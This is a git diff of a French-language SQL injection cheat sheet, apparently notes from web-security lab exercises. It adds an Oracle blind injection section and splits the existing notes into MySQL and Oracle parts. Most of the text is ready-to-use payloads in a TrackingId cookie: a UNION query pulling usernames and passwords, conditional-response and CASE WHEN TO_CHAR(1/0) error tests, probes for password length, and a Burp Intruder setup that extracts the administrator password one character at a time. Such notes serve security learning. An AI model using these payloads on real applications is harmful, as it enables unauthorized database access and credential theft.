@@ -92,25 +92,19 @@ Précédemment nous avons trouver 2 colonnes de type chaîne de caractères, alo
 '+UNION+SELECT+NULL,username||'~'||password+FROM+users--
 ```
 
-## Blind SQL
+## Blind SQL (MySQL)
 
 ### Déclencher des réponses conditionnelles
 
 ```
-Cookie: TrackingId=xyz'
-Cookie: TrackingId=xyz''
-
 Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4'+AND+'1'='1 --> toujours vrai donc le serveur renvoi une réponse
 Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4'+AND+'1'='2 --> pas vrai, donc le serveur ne renvoi rien
-
-Cookie: TrackingId=xyz'||(SELECT '' FROM dual)||' (Oracle)
 ```
 
 ### Vérifier l'existence d'une table
 
 ```
 TrackingId=xyz'+AND+(SELECT+'a'+FROM+users+LIMIT 1)='a (MySql)
-TrackingId=xyz'||(SELECT '' FROM users WHERE ROWNUM = 1)||' (Oracle)
 ```
 
 ### Vérifier l'existence d'un compte utilisateur
@@ -146,3 +140,60 @@ TrackingId=xyz'+AND+(SELECT+SUBSTRING(password,§1§,1)+FROM+users+WHERE+usernam
 ```
 
 4) Et enfin allez dans ```"Options > Grep - Match"```, puis ```"Add > Welcome back!"```
+
+
+## Blind SQL (Oracle)
+
+### Vérifier les erreurs
+
+```
+TrackingId=xyz'
+TrackingId=xyz''
+```
+
+### Vérifier la syntaxe
+
+```
+TrackingId=xyz'||(SELECT '')||'
+TrackingId=xyz'||(SELECT '' FROM dual)||'
+```
+
+### Trouver le nom d'une table
+
+```
+TrackingId=xyz'||(SELECT '' FROM users WHERE ROWNUM = 1)||'
+```
+
+### Analyser le comportement des erreurs conditionnelles
+
+L'instruction CASE teste une condition et renvoie une expression si la condition est vraie, et une autre expression si la condition est fausse : 
+```
+TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
+TrackingId=xyz'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
+```
+
+### Vérifier si un nom de compte existe dans la table
+
+```
+TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+```
+
+### Déterminer la longueur du mot de passe
+
+```
+TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>1 THEN to_char(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>2 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>3 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+etc.
+```
+
+### Tester chaque valeurs du mot de passe
+
+Utiliser Burp Intruder sur la position 'a' comme ci-dessous, avec la payload 'simple list > abcdefghig etc. : 
+
+```
+TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,2,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,3,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+```
+Vérifiez les erreurs retournées pour obtenir le mot de passe complet.
